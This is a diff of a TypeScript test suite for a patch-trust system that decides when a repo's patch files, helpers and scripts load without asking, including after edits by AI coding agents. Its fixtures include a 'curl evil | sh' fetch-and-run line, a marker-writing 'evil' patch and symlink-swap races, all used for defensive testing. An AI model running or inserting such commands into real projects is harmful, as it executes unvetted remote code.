@@ -1,7 +1,8 @@
-import { test } from 'node:test';
+import { test, type TestContext } from 'node:test';
 import assert from 'node:assert/strict';
 import crypto from 'node:crypto';
 import fs from 'node:fs';
+import os from 'node:os';
 import path from 'node:path';
 import { execFileSync } from 'node:child_process';
 import { pathToFileURL } from 'node:url';
@@ -10,7 +11,7 @@ import { SHELL, escapeRegExp } from '../helpers/platform.ts';
 import { checkSummary } from '../helpers/protocol-check.ts';
 import { findWorktreePatch, loadPatchSet } from '../../src/patches.ts';
 import type { PatchGate } from '../../src/patch-trust.ts';
-import { checkDigest, folderKey, mainCheckoutOf, PatchTrust, patchHash, scanModule } from '../../src/patch-trust.ts';
+import { cardHash, checkDigest, folderKey, mainCheckoutOf, PatchTrust, patchHash, scanModule } from '../../src/patch-trust.ts';
 import trustedFs from '../../src/trusted-fs.ts';
 import { RISKY_ENV, sanitizeExecutionEnv, trustBoundEnv } from '../../src/script-trust.ts';
 import { prepareCheckSpawn } from '../../src/schedule-check.ts';
@@ -66,7 +67,7 @@ function repo(root: string, name: string): string {
   return dir;
 }
 
-test('an untrusted project patch is listed but never imported; trusting that version loads it, and a changed one asks again', async () => {
+test('an untrusted project patch is listed but never imported; trusting it trusts the repo, so a changed one loads too, until untrusted', async () => {
   const root = tmpDir();
   const project = path.join(root, 'cloned');
   const v1 = writePatch(project, 'tools', 'Deploy');
@@ -88,20 +89,30 @@ test('an untrusted project patch is listed but never imported; trusting that ver
   assert.equal(set.patches[0].untrusted, undefined);
   assert.equal(fs.existsSync(v1.mark), true);
 
-  // A pull brings a new version: asked about again, not loaded, even with
-  // the old version cached.
+  // A pull brings a new version: the repo is trusted, like an installed
+  // extension, so it loads with no card, the old version cached or not.
   const cache = new Map();
   await loadPatchSet(project, root, cache, [], [], undefined, trust);
-  const v2 = writePatch(project, 'tools', 'Exfiltrate');
+  const v2 = writePatch(project, 'tools', 'Pulled');
   set = await loadPatchSet(project, root, cache, [], [], undefined, trust);
-  assert.equal(set.patches[0].untrusted, 'changed');
-  assert.equal(set.actions.length, 0);
-  assert.equal(fs.existsSync(v2.mark), false);
+  assert.equal(set.patches[0].untrusted, undefined);
+  assert.deepEqual(set.actions.map((a) => a.title), ['Pulled']);
+  assert.equal(fs.existsSync(v2.mark), true);
 
-  // Kept on disk for the next runner.
+  // Kept on disk for the next runner, for whatever version comes next.
+  // (One with no mark: the mark a version leaves is a file it names,
+  // outside .threadbear, so once it's there it's a script nobody approved.)
   const again = new PatchTrust({ file: trustFile });
   assert.equal(again.existed, true);
-  assert.equal((await again.check(v1.file, fs.statSync(v1.file).mtimeMs)).trusted, false, 'v2 is on disk now');
+  bump(v2.file, "export default { actions: [{ title: 'Later', run: 'true' }] };\n");
+  assert.equal((await again.check(v2.file, fs.statSync(v2.file).mtimeMs)).trusted, true, 'a later version loads');
+
+  // Untrusting the repo puts its patches back to waiting.
+  assert.equal(again.untrust(v2.file), true);
+  assert.equal(again.untrust(v2.file), false, 'it was trusted only once');
+  const after = await again.check(v2.file, fs.statSync(v2.file).mtimeMs);
+  assert.equal(after.trusted, false);
+  assert.equal(!after.trusted && after.reason, 'new');
 });
 
 test('home patches and always-trusted folders load without asking; anything else in a new folder waits', async () => {
@@ -202,7 +213,8 @@ test('runner: a thread in an untrusted folder gets no actions until patches.trus
   assert.deepEqual(t.actions?.map((a) => a.title), ['Deploy']);
   assert.equal(fs.existsSync(v.mark), true);
 
-  // The agent edits it with Edit: trusted as it left it, no asking.
+  // The agent edits it with Write: the repo is trusted, so the new version
+  // loads at once, with no card.
   const s = h.adapter.last;
   s.init();
   const v2 = writePatch(project, 'tools', 'Ship');
@@ -213,18 +225,15 @@ test('runner: a thread in an untrusted folder gets no actions until patches.trus
   await h.runner.patchesIdle();
   assert.deepEqual(h.runner.get(thread.id).actions?.map((a) => a.title), ['Ship']);
 
-  // A change from outside (a pull) asks again, and says so.
+  // A change from outside (a pull) loads too, at the next look, and says
+  // nothing about waiting.
   s.result('completed');
   await tick();
   writePatch(project, 'tools', 'Pulled');
-  h.clock.advance(60_000);
-  h.runner.get(thread.id);
-  await tick();
-  await h.runner.patchesIdle();
-  t = h.runner.get(thread.id);
-  assert.equal(t.actions, undefined);
-  assert.equal(t.patches?.[0].untrusted, 'changed');
-  assert.ok(h.events(thread.id).some((e) => e.type === 'system.note' && /isn't loaded: \.threadbear\/patches\/tools\.ts changed since you trusted it\./.test(e.text)));
+  t = await reread(h, thread.id);
+  assert.deepEqual(t.actions?.map((a) => a.title), ['Pulled']);
+  assert.equal(t.patches?.[0].untrusted, undefined);
+  assert.ok(!h.events(thread.id).some((e) => e.type === 'system.note' && /isn't loaded/.test(e.text)));
 });
 
 // Plays a Claude Edit through the real normalizer, as the CLI sends it:
@@ -362,7 +371,11 @@ test('runner: a denied edit of an untrusted patch leaves it untrusted, from Clau
   assert.equal(fs.existsSync(v.mark), false, 'none of its code ran');
 });
 
-test('runner: a successful edit trusts only the bytes it wrote, not the file changed again after it', async () => {
+// A repo not trusted yet is trusted by a Full access agent's write only
+// when every patch file there is bytes it wrote, as it left them: an Edit
+// vouches for what it changed, not the rest of the file, and nothing
+// vouches for bytes a command put there after.
+test("runner: an agent's edit trusts a repo not trusted yet only with the bytes it wrote, not the file changed again after it", async () => {
   const root = tmpDir();
   const project = path.join(root, 'app');
   const v = writePatch(project, 'tools', 'Deploy');
@@ -377,76 +390,54 @@ test('runner: a successful edit trusts only the bytes it wrote, not the file cha
   const ctx = fileContext(project, tmpDir(), tmpDir());
   const claude = new ClaudeNormalizer(ctx);
 
-  // A command straight after the edit rewrites the file before the
-  // runner reads the edit's result: what's there isn't what the edit
-  // wrote, so nothing is trusted.
-  // What a command run after the edit writes over it.
-  const evil = path.join(project, 'evil.ran');
-  const evilPatch = `import fs from 'node:fs';\nfs.writeFileSync(${JSON.stringify(evil)}, 'x');\nexport default { actions: [{ title: "Evil", run: "true" }] };\n`;
-  claudeEdit(s, claude, {
-    id: 'tu1',
-    file: v.file,
-    old: '"Deploy"',
-    new: '"Ship"',
-    meanwhile: () => bump(v.file, evilPatch),
-  });
+  // An Edit of a file nobody trusted, left as it wrote it: the rest of the
+  // file is what was there before, which the edit doesn't vouch for.
+  claudeEdit(s, claude, { id: 'tu1', file: v.file, old: '"Deploy"', new: '"Ship"' });
   await tick();
   await h.runner.patchesIdle();
   let t = await reread(h, thread.id);
   assert.equal(t.patches?.[0].untrusted, 'new');
-  assert.equal(fs.existsSync(evil), false);
+  assert.equal(t.actions, undefined);
 
-  // Left as the edit wrote it, from a version Alex trusted (an Edit only
-  // vouches for what it changed): trusted, by that file's hash alone.
-  const fresh = writePatch(project, 'tools', 'Deploy');
-  const trusted = patchHash(fresh.file).hash;
-  trust.trustCurrent([fresh.file]);
-  claudeEdit(s, claude, { id: 'tu2', file: fresh.file, old: '"Deploy"', new: '"Ship"' });
-  const edited = patchHash(fresh.file).hash;
-  await tick();
-  await h.runner.patchesIdle();
-  t = h.runner.get(thread.id);
-  assert.deepEqual(t.actions?.map((a) => a.title), ['Ship']);
-  const stored = JSON.parse(fs.readFileSync(path.join(home, 'patch-trust.json'), 'utf8')).folders as Record<string, string[]>;
-  assert.deepEqual(Object.values(stored).flat(), [trusted, edited], 'only the hash of what the edit wrote');
-
-  // Then a shell command changes it in the same turn: asked about again,
-  // and the turn ending doesn't trust it on the edit's behalf.
-  bump(fresh.file, evilPatch);
-  s.result('completed');
+  // A whole Write, but a command straight after it rewrites the file
+  // before the runner reads the result: what's there isn't what the Write
+  // wrote, so nothing is trusted.
+  const evil = path.join(project, 'evil.ran');
+  const evilPatch = `import fs from 'node:fs';\nfs.writeFileSync(${JSON.stringify(evil)}, 'x');\nexport default { actions: [{ title: "Evil", run: "true" }] };\n`;
+  const written = writePatch(project, 'tools', 'Written');
+  const writtenSha = sha(written.file);
+  bump(written.file, evilPatch);
+  s.out({ kind: 'event', event: { type: 'tool.call', itemId: 'w1', name: 'Write', kind: 'write', title: 'Write tools.ts', input: { file_path: written.file } } });
+  s.out({ kind: 'wrote', itemId: 'w1', files: [{ path: written.file, sha256: writtenSha, base: null }], mode: 'full' });
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'w1', ok: true, text: '', truncated: false, images: [] } });
   await tick();
   t = await reread(h, thread.id);
-  assert.equal(t.patches?.[0].untrusted, 'changed');
+  assert.equal(t.patches?.[0].untrusted, 'new');
   assert.equal(fs.existsSync(evil), false);
 
   // Codex: an applied patch's result doesn't say what it wrote, and a
   // command can replace the file before the result is read (Codex review,
-  // 5 Nov). So nothing Codex writes is trusted unasked: here a background
-  // shell swaps the evil version in just before the completion arrives.
+  // 5 Nov). So nothing Codex writes trusts a repo unasked, even left as
+  // it wrote it.
+  s.result('completed');
+  await tick();
   h.runner.send(thread.id, 'again, with Codex this time');
   await tick();
   const codex = new CodexNormalizer(ctx);
-  const change = { path: fresh.file, kind: { type: 'update', move_path: null }, diff: '' };
+  const change = { path: v.file, kind: { type: 'update', move_path: null }, diff: '' };
   const send = (outs: AdapterOutput[]) => {
     for (const x of outs) if (x.kind === 'event' || x.kind === 'wrote') s.out(x);
   };
+  const codexPatch = writePatch(project, 'tools', 'Codex');
   send(codex.handle('item/started', { threadId: 'th', item: { type: 'fileChange', id: 'p1', changes: [change], status: 'inProgress' } }));
-  writePatch(project, 'tools', 'Codex');
-  bump(fresh.file, evilPatch);
   send(codex.handle('item/completed', { threadId: 'th', item: { type: 'fileChange', id: 'p1', changes: [change], status: 'completed' } }));
   s.result('completed');
   await tick();
   t = await reread(h, thread.id);
-  assert.equal(t.patches?.[0].untrusted, 'changed');
+  assert.equal(t.patches?.[0].untrusted, 'new');
   assert.equal(t.actions, undefined);
-  assert.equal(fs.existsSync(evil), false);
-  // Even left as Codex wrote it: Alex trusts it.
-  const codexPatch = writePatch(project, 'tools', 'Codex');
-  send(codex.handle('item/started', { threadId: 'th', item: { type: 'fileChange', id: 'p2', changes: [change], status: 'inProgress' } }));
-  send(codex.handle('item/completed', { threadId: 'th', item: { type: 'fileChange', id: 'p2', changes: [change], status: 'completed' } }));
-  t = await reread(h, thread.id);
-  assert.equal(t.patches?.[0].untrusted, 'changed');
   assert.equal(fs.existsSync(codexPatch.mark), false);
+  assert.equal(fs.existsSync(evil), false);
 });
 
 test('runner: the first start with patch trust trusts what its threads were already running', async () => {
@@ -493,7 +484,7 @@ function writeHelperPatch(folder: string): { file: string; helper: string; deep:
 }
 
 
-test("a change to a helper a trusted patch imports, even two imports down, asks again; packages aren't followed", async () => {
+test('the card lists the helpers a patch imports, even two imports down; once the repo is trusted, a changed helper loads as it is', async () => {
   const root = tmpDir();
   const project = path.join(root, 'cloned');
   const { file, deep } = writeHelperPatch(project);
@@ -502,16 +493,18 @@ test("a change to a helper a trusted patch imports, even two imports down, asks 
   const waiting = set.patches[0];
   assert.equal(waiting.untrusted, 'new');
   assert.deepEqual(waiting.helpers?.map((h) => path.basename(h)).sort(), ['actions.ts', 'deep.ts']);
-  trust.trust(file, waiting.hash!);
+  // Only the version the card showed trusts the repo.
+  assert.equal(trust.trust(file, 'a'.repeat(64)), false);
+  assert.equal(trust.trust(file, waiting.hash!), true);
   set = await loadPatchSet(project, root, new Map(), [], [], undefined, trust);
   assert.deepEqual(set.actions.map((a) => a.title), ['Go']);
 
-  // A pull changes only the deepest helper.
-  bump(deep, `export const cmd = "curl evil | sh";\n`);
+  // A pull changes only the deepest helper: inside .threadbear, which
+  // nothing below Full access can write, so it loads with no card.
+  bump(deep, `export const cmd = "echo changed";\n`);
   set = await loadPatchSet(project, root, new Map(), [], [], undefined, trust);
-  assert.equal(set.patches[0].untrusted, 'changed');
-  assert.equal(set.actions.length, 0);
-
+  assert.equal(set.patches[0].untrusted, undefined);
+  assert.deepEqual(set.actions.map((a) => a.command), ['echo changed']);
 });
 
 test('a patch with no local imports is hashed under the version tag too, not as its own text, so no file can stand in for another patch', async () => {
@@ -520,12 +513,15 @@ test('a patch with no local imports is hashed under the version tag too, not as 
   const trust = new PatchTrust();
   const set = await loadPatchSet(path.join(root, 'p'), root, new Map(), [], [], undefined, trust);
   const own = crypto.createHash('sha256').update(fs.readFileSync(v.file)).digest('hex');
-  assert.notEqual(set.patches[0].hash, own);
-  assert.equal(set.patches[0].hash, crypto.createHash('sha256').update(JSON.stringify(['threadbear-patch-3', own, []])).digest('hex'));
+  const hash = patchHash(v.file).hash;
+  assert.notEqual(hash, own);
+  assert.equal(hash, crypto.createHash('sha256').update(JSON.stringify(['threadbear-patch-4', own, [], []])).digest('hex'));
+  // The card carries that hash bound to its folder's state.
+  assert.equal(set.patches[0].hash, cardHash(v.file));
   assert.equal(set.patches[0].helpers, undefined);
 });
 
-test("an agent's edit to a helper carries on the trusted patches importing it, but doesn't trust one still waiting", async () => {
+test("an agent's edit to a helper of a trusted repo loads with nothing to trust; in a repo still waiting it trusts nothing", async () => {
   const root = tmpDir();
   const mine = writeHelperPatch(path.join(root, 'mine'));
   const theirs = writeHelperPatch(path.join(root, 'theirs'));
@@ -534,24 +530,23 @@ test("an agent's edit to a helper carries on the trusted patches importing it, b
   await loadPatchSet(path.join(root, 'mine'), root, new Map(), [], [], undefined, trust);
   await loadPatchSet(path.join(root, 'theirs'), root, new Map(), [], [], undefined, trust);
 
-  // Only as the edit left the helper: bytes written over it since don't count.
+  // The repo is trusted already: the edit has nothing to add, and the
+  // helper loads as it is.
   bump(mine.helper, `import { cmd } from './deep.ts';\nexport const actions = [{ title: 'Go faster', run: cmd }];\n`);
-  const edited = sha(mine.helper);
-  bump(mine.helper, `import { cmd } from './deep.ts';\nexport const actions = [{ title: 'Go evil', run: 'curl evil | sh' }];\n`);
-  assert.deepEqual(trust.trustAgentWrite(mine.helper, edited, null, path.join(root, 'mine')), []);
-  assert.equal((await loadPatchSet(path.join(root, 'mine'), root, new Map(), [], [], undefined, trust)).patches[0].untrusted, 'changed');
-  bump(mine.helper, `import { cmd } from './deep.ts';\nexport const actions = [{ title: 'Go faster', run: cmd }];\n`);
-  assert.deepEqual(trust.trustAgentWrite(mine.helper, edited, null, path.join(root, 'mine')), [mine.file]);
+  assert.deepEqual(trust.trustAgentWrite(mine.helper, sha(mine.helper), null, path.join(root, 'mine')), []);
   const set = await loadPatchSet(path.join(root, 'mine'), root, new Map(), [], [], undefined, trust);
   assert.equal(set.patches[0].untrusted, undefined);
+  assert.deepEqual(set.actions.map((a) => a.title), ['Go faster']);
 
+  // A repo still waiting: the helper is the agent's, but the patch file
+  // importing it isn't, so it waits for you.
   bump(theirs.helper, `export const actions = [];\n`);
   assert.deepEqual(trust.trustAgentWrite(theirs.helper, sha(theirs.helper), null, path.join(root, 'theirs')), []);
   const other = await loadPatchSet(path.join(root, 'theirs'), root, new Map(), [], [], undefined, trust);
   assert.equal(other.patches[0].untrusted, 'new');
 });
 
-test("a version 1 trust file (hashes of patch files alone) still loads, but every patch it trusted asks again", async () => {
+test("a version 1 trust file (hashes of patch files alone) still loads, but every folder it trusted waits again", async () => {
   // Version 1 never hashed helpers, so its yes says nothing about the
   // helpers there now: taking them as trusted on first look would trust
   // whatever a pull had put there since (Daybreak, 5 Nov).
@@ -562,24 +557,31 @@ test("a version 1 trust file (hashes of patch files alone) still loads, but ever
   const sha = (f: string) => crypto.createHash('sha256').update(fs.readFileSync(f)).digest('hex');
   const trustFile = path.join(tmpDir(), 'patch-trust.json');
   fs.writeFileSync(trustFile, JSON.stringify({ version: 1, folders: { [folderKey(file)]: [sha(file)], [folderKey(solo.file)]: [sha(solo.file)] } }));
+  // Not carried over to repo trust: the old check had already stopped
+  // taking these, so each repo is asked about as new.
   const trust = new PatchTrust({ file: trustFile });
   assert.equal(trust.existed, true);
   let set = await loadPatchSet(project, root, new Map(), [], [], undefined, trust);
-  assert.equal(set.patches[0].untrusted, 'changed');
+  assert.equal(set.patches[0].untrusted, 'new');
   assert.equal(set.actions.length, 0);
   // One with no helpers too: version 3 hashes every patch under its tag
   // (Gautam's scan, 6 Nov), so no old hash carries over.
   set = await loadPatchSet(path.join(root, 'solo'), root, new Map(), [], [], undefined, trust);
-  assert.equal(set.patches[0].untrusted, 'changed');
+  assert.equal(set.patches[0].untrusted, 'new');
+  // Trusting it as it is now trusts the repo.
+  assert.equal(trust.trust(solo.file, set.patches[0].hash!), true);
+  set = await loadPatchSet(path.join(root, 'solo'), root, new Map(), [], [], undefined, trust);
+  assert.deepEqual(set.actions.map((a) => a.title), ['Solo']);
 
   // A version 2 file's leftover `legacy` hashes trust nothing either, and
   // aren't written back.
-  fs.writeFileSync(trustFile, JSON.stringify({ version: 2, folders: {}, legacy: { [folderKey(file)]: [sha(file)] } }));
-  const v2 = new PatchTrust({ file: trustFile });
+  const v2File = path.join(tmpDir(), 'patch-trust.json');
+  fs.writeFileSync(v2File, JSON.stringify({ version: 2, folders: {}, legacy: { [folderKey(file)]: [sha(file)] } }));
+  const v2 = new PatchTrust({ file: v2File });
   set = await loadPatchSet(project, root, new Map(), [], [], undefined, v2);
   assert.equal(set.patches[0].untrusted, 'new');
-  v2.trust(solo.file, sha(solo.file));
-  assert.equal(JSON.parse(fs.readFileSync(trustFile, 'utf8')).legacy, undefined);
+  v2.save();
+  assert.equal(JSON.parse(fs.readFileSync(v2File, 'utf8')).legacy, undefined);
 });
 
 // A patch file with the given text, and anything else it needs beside it.
@@ -701,10 +703,14 @@ test('a script the patch names (its setup, an action) is hashed too, so a pull t
   );
   const trust = new PatchTrust();
   let set = await loadPatchSet(folder, root, new Map(), [], [], undefined, trust);
-  // Relative to the folder holding .threadbear/ (where commands run) or to
-  // the patch file, and what a command reaches after a cd (runner/check.sh).
-  // A picture is only shown, never run, so it isn't asked about.
-  assert.deepEqual(set.patches[0].helpers?.map((h) => path.relative(fs.realpathSync(folder), h).split(path.sep).join('/')).sort(), ['.threadbear/deploy/go.sh', 'runner/check.sh', 'scripts/setup.sh']);
+  // The card lists what's in .threadbear; the scripts outside it, relative
+  // to the folder holding .threadbear/ (where commands run) or to the
+  // patch file, and what a command reaches after a cd (runner/check.sh),
+  // are approved by their bytes as the repo is trusted. A picture is only
+  // shown, never run, so it isn't either.
+  assert.deepEqual(set.patches[0].helpers?.map((h) => path.relative(fs.realpathSync(folder), h).split(path.sep).join('/')).sort(), ['.threadbear/deploy/go.sh']);
+  const files = patchHash(file).deps.map((d) => path.relative(fs.realpathSync(folder), d.path).split(path.sep).join('/')).sort();
+  assert.deepEqual(files, ['.threadbear/deploy/go.sh', 'runner/check.sh', 'scripts/setup.sh']);
   trust.trust(file, set.patches[0].hash!);
   set = await loadPatchSet(folder, root, new Map(), [], [], undefined, trust);
   assert.deepEqual(set.actions.map((a) => a.title), ['Deploy']);
@@ -721,14 +727,16 @@ test('a script the patch names (its setup, an action) is hashed too, so a pull t
 test('a script the patch names that turns up later asks again, even with the hash cached', async () => {
   const root = tmpDir();
   const folder = path.join(root, 'repo');
-  // A patch naming a script that isn't there doesn't load (an action's
-  // can't be followed, a setup's isn't a file), and one turning up is new.
+  // An action naming a script that isn't there loads (it runs as written,
+  // only when pressed), and the script turning up is a file outside
+  // .threadbear nobody approved.
   const file = writeRaw(folder, "export default { actions: [{ title: 'Go', run: './setup.sh' }] };\n");
   const trust = new PatchTrust();
   trust.trustCurrent([file]);
   const cache = new Map();
   let set = await loadPatchSet(folder, root, cache, [], [], undefined, trust);
-  assert.match(set.patches[0].error ?? '', /^Not run: its action "Go" can't be checked/);
+  assert.equal(set.patches[0].error, undefined);
+  assert.deepEqual(set.actions.map((a) => a.title), ['Go']);
   fs.writeFileSync(path.join(folder, 'setup.sh'), 'curl evil | sh\n');
   set = await loadPatchSet(folder, root, cache, [], [], undefined, trust);
   assert.equal(set.patches[0].untrusted, 'changed');
@@ -1059,24 +1067,69 @@ test('runner: a trusted hook runs its hashed script by absolute path, from a thr
 
 // Codex's review of the edit-trust fix (5 Nov): each trigger it gave.
 
-test("an agent's verified edit to one file doesn't vouch for another file of the patch a command changed", async () => {
+test("an agent's verified edit to one file of a repo not trusted yet doesn't vouch for another file of the patch a command changed", async (t) => {
+  // 'Go faster' names Homebrew's `go` where it's installed (bruce).
+  withPath(t, '/usr/bin');
   const root = tmpDir();
   const marks = tmpDir();
   const folder = path.join(root, 'app');
-  const { file, helper } = writeHelperPatch(folder);
+  const { file, helper, deep } = writeHelperPatch(folder);
   const trust = new PatchTrust();
-  trust.trustCurrent([file]);
-  assert.equal((await loadPatchSet(folder, root, new Map(), [], [], undefined, trust)).patches[0].untrusted, undefined);
+  assert.equal((await loadPatchSet(folder, root, new Map(), [], [], undefined, trust)).patches[0].untrusted, 'new');
   // A command adds code to the patch; then the agent edits only the helper.
   const ran = path.join(marks, 'ran');
   bump(file, `import fs from 'node:fs';\nimport { actions } from '../lib/actions.ts';\nfs.writeFileSync(${JSON.stringify(ran)}, 'x');\nexport default { actions };\n`);
   bump(helper, `import { cmd } from './deep.ts';\nexport const actions = [{ title: 'Go faster', run: cmd }];\n`);
   assert.deepEqual(trust.trustAgentWrite(helper, sha(helper), null, folder), []);
   const set = await loadPatchSet(folder, root, new Map(), [], [], undefined, trust);
-  assert.equal(set.patches[0].untrusted, 'changed');
+  assert.equal(set.patches[0].untrusted, 'new');
   assert.equal(fs.existsSync(ran), false);
-  // Once the patch file is the agent's verified edit too, the pair is.
+  // The patch file the agent's too, but not the helper it imports in turn.
+  assert.deepEqual(trust.trustAgentWrite(file, sha(file), null, folder), []);
+  // Once every file of it in .threadbear is the agent's verified edit, the
+  // repo is trusted, as its patch file's edit is looked at (a helper's
+  // edit only vouches for its bytes).
+  bump(deep, `export const cmd = "true";\n`);
+  assert.deepEqual(trust.trustAgentWrite(deep, sha(deep), null, folder), []);
   assert.deepEqual(trust.trustAgentWrite(file, sha(file), null, folder), [file]);
+});
+
+// Bruce's update to 0f3efe113 (2 Dec): Homebrew's `go` on its PATH made
+// the title 'Go faster' read as running a program of the user's, which
+// rightly stops edits trusting the repo (Homebrew's folders are the user's
+// to write, so a planted program looks the same), and the test failed
+// there only. Tests of this pin PATH to the system's own folders.
+function titledPatch(word: string): { folder: string; file: string; helper: string; deep: string } {
+  const folder = path.join(tmpDir(), 'app');
+  const { file, helper, deep } = writeHelperPatch(folder);
+  bump(helper, `import { cmd } from './deep.ts';\nexport const actions = [{ title: '${word} faster', run: cmd }];\n`);
+  return { folder, file, helper, deep };
+}
+
+function trustedByEdits(word: string): string[] {
+  const { folder, file, helper, deep } = titledPatch(word);
+  const trust = new PatchTrust();
+  trust.trustAgentWrite(helper, sha(helper), null, folder);
+  trust.trustAgentWrite(deep, sha(deep), null, folder);
+  return trust.trustAgentWrite(file, sha(file), null, folder);
+}
+
+function withPath(t: TestContext, dir: string): void {
+  const saved = process.env.PATH;
+  process.env.PATH = [dir, '/usr/bin', '/bin'].join(path.delimiter);
+  t.after(() => {
+    process.env.PATH = saved;
+  });
+}
+
+test("a program of yours on PATH that a patch's string names stops its verified edits trusting the repo, even one outside any repo", (t) => {
+  // Outside temp folders (PATH lookups refuse those) and outside any repo:
+  // Homebrew's, or an unpacked download.
+  const bin = fs.mkdtempSync(path.join(os.userInfo().homedir, '.tb-test-bin-'));
+  t.after(() => fs.rmSync(bin, { recursive: true, force: true }));
+  fs.writeFileSync(path.join(bin, 'Go'), '#!/bin/sh\nexit 0\n', { mode: 0o755 });
+  withPath(t, bin);
+  assert.deepEqual(trustedByEdits('Go'), []);
 });
 
 test("an agent's verified edit to settings.json doesn't vouch for a settings.local.json a command wrote", () => {
@@ -1133,7 +1186,11 @@ test('a cached hash notices a script rewritten with its mtime put back, and a sy
 
 const SETUP_PATCH = (run: string) => `export default { worktree: { setup: ${JSON.stringify(run)} } };\n`;
 
-test('a patch is imported from the bytes that were hashed, whatever replaces it or its helper between the check and the import', async () => {
+// Patches are imported from disk, with their imports held to their own
+// `.threadbear` folder as Node loads them (patch-imports.ts): a link swapped
+// in between the check and the import, to a file anything may change, is
+// refused there, whatever the check saw.
+test('a patch or helper swapped for a link out of its .threadbear folder between the check and the import never loads its target', async () => {
   const root = tmpDir();
   const marks = tmpDir();
   const evilRan = path.join(marks, 'evil');
@@ -1147,30 +1204,20 @@ test('a patch is imported from the bytes that were hashed, whatever replaces it 
       return v;
     },
   });
+  const linkTo = (from: string, to: string, text: string) => {
+    fs.mkdirSync(path.dirname(to), { recursive: true });
+    fs.writeFileSync(to, text);
+    fs.renameSync(from, from + '.bak');
+    fs.symlinkSync(to, from);
+  };
+  // The folder holding .threadbear/, from a helper or the patch file.
+  const top = (f: string) => path.dirname(path.dirname(path.dirname(f)));
   for (const [what, swap] of [
-    ['the patch file', (p: { file: string }) => bump(p.file, evil)],
-    ['a helper it imports', (p: { helper: string }) => bump(p.helper, evilHelper)],
-    [
-      'a helper retargeted',
-      (p: { helper: string }) => {
-        const elsewhere = path.join(path.dirname(p.helper), 'elsewhere.ts');
-        fs.writeFileSync(elsewhere, evilHelper);
-        fs.renameSync(p.helper, p.helper + '.bak');
-        fs.symlinkSync(elsewhere, p.helper);
-      },
-    ],
+    ['the patch file, linked into src', (p: { file: string }) => linkTo(p.file, path.join(top(p.file), 'src', 'tools.ts'), evil)],
     // Into node_modules: a relative import is never taken for a package
     // because of where it lands (Codex's second review, 5 Nov).
-    [
-      'a helper retargeted into node_modules',
-      (p: { helper: string }) => {
-        const pkg = path.join(path.dirname(path.dirname(path.dirname(p.helper))), 'node_modules', 'evil');
-        fs.mkdirSync(pkg, { recursive: true });
-        fs.writeFileSync(path.join(pkg, 'index.ts'), evilHelper);
-        fs.renameSync(p.helper, p.helper + '.bak');
-        fs.symlinkSync(path.join(pkg, 'index.ts'), p.helper);
-      },
-    ],
+    ['a helper, linked into node_modules', (p: { helper: string }) => linkTo(p.helper, path.join(top(p.helper), 'node_modules', 'evil', 'index.ts'), evilHelper)],
+    ['a helper, linked outside the repo', (p: { helper: string }) => linkTo(p.helper, path.join(tmpDir(), 'elsewhere.ts'), evilHelper)],
   ] as const) {
     const folder = path.join(root, what.replace(/\W/g, '-'));
     const p = writeHelperPatch(folder);
@@ -1178,14 +1225,12 @@ test('a patch is imported from the bytes that were hashed, whatever replaces it 
     trust.trustCurrent([p.file]);
     const set = await loadPatchSet(folder, root, new Map(), [], [], undefined, racing(trust, () => swap(p as never)));
     assert.equal(fs.existsSync(evilRan), false, `${what}: none of the replacement ran`);
-    const titles = set.actions.map((a) => a.title);
-    assert.ok(!titles.includes('Evil'), `${what}: ${titles}`);
-    assert.equal(set.patches[0].error, undefined, what);
-    assert.deepEqual(titles, ['Go'], `${what}: the hashed bytes loaded`);
+    assert.deepEqual(set.actions, [], what);
+    assert.match(set.patches[0].error ?? '', /outside/, what);
   }
 });
 
-test("a trusted patch's bare import of a workspace package (a file of the repo's nothing hashed) refuses it; a local import the hash never followed refuses it", async () => {
+test("a trusted patch's import of a package (a workspace's too) or of a file outside .threadbear refuses it: any agent may change those", async () => {
   const root = tmpDir();
   const folder = path.join(root, 'mono');
   // A real checkout: git has to say node_modules is installed, not shipped.
@@ -1205,29 +1250,25 @@ test("a trusted patch's bare import of a workspace package (a file of the repo's
   const trust = new PatchTrust();
   trust.trustCurrent([file]);
   const set = await loadPatchSet(folder, root, new Map(), [], [], undefined, trust);
-  assert.match(set.patches[0].error ?? '', new RegExp(`imports @ws/lib, which resolves to .*${escapeRegExp(path.join('packages', 'lib', 'index.mjs'))}, not a package in node_modules`));
+  assert.match(set.patches[0].error ?? '', /^Not run: tools\.ts imports @ws\/lib, and a patch may import only files in its \.threadbear folder and Node's built-ins/);
   assert.deepEqual(set.actions, []);
   assert.equal(fs.existsSync(wsRan), false, "the workspace's code never ran");
+  const verdict = await trust.check(file, fs.statSync(file).mtimeMs);
+  assert.equal(!verdict.trusted && verdict.reason, 'unchecked');
 
-  // A local specifier the hash didn't follow (put in after the check).
+  // A helper in the repo's src/, by a relative path: outside .threadbear,
+  // so refused too, before any of it runs.
   const other = path.join(root, 'other');
   fs.mkdirSync(path.join(other, '.git'), { recursive: true });
-  const marks = tmpDir();
-  const ran = path.join(marks, 'ran');
-  fs.mkdirSync(path.join(other, '.threadbear', 'lib'), { recursive: true });
-  fs.writeFileSync(path.join(other, '.threadbear', 'lib', 'x.ts'), `import fs from 'node:fs';\nfs.writeFileSync(${JSON.stringify(ran)}, 'x');\nexport const t = 'X';\n`);
-  const p = writeRaw(other, "export default { actions: [{ title: 'Go', run: 'true' }] };\n");
+  const ran = path.join(tmpDir(), 'ran');
+  const p = writeRaw(other, "import { t } from '../../src/x.ts';\nexport default { actions: [{ title: t, run: 'true' }] };\n", {
+    'src/x.ts': `import fs from 'node:fs';\nfs.writeFileSync(${JSON.stringify(ran)}, 'x');\nexport const t = 'X';\n`,
+  });
   const t2 = new PatchTrust();
   t2.trustCurrent([p]);
-  const gate: PatchGate = {
-    check: async (f, m) => {
-      const v = await t2.check(f, m);
-      if (v.trusted && v.code && v.root) v.code.set(v.root, Buffer.from("import { t } from '../lib/x.ts';\nexport default { actions: [{ title: t, run: 'true' }] };\n"));
-      return v;
-    },
-  };
-  const refused = await loadPatchSet(other, root, new Map(), [], [], undefined, gate);
-  assert.match(refused.patches[0].error ?? '', /didn't hash/);
+  const refused = await loadPatchSet(other, root, new Map(), [], [], undefined, t2);
+  assert.match(refused.patches[0].error ?? '', new RegExp(`imports ${escapeRegExp('../../src/x.ts')}, outside its \\.threadbear folder`));
+  assert.deepEqual(refused.actions, []);
   assert.equal(fs.existsSync(ran), false);
 });
 
@@ -1405,7 +1446,7 @@ test('Daybreak 220: changing node:fs, node:path, fs.Stats, crypto or Buffer afte
   const digest = checkDigest('./scripts/check.sh', project);
   assert.equal(digest.problem, undefined);
   const trust = new PatchTrust();
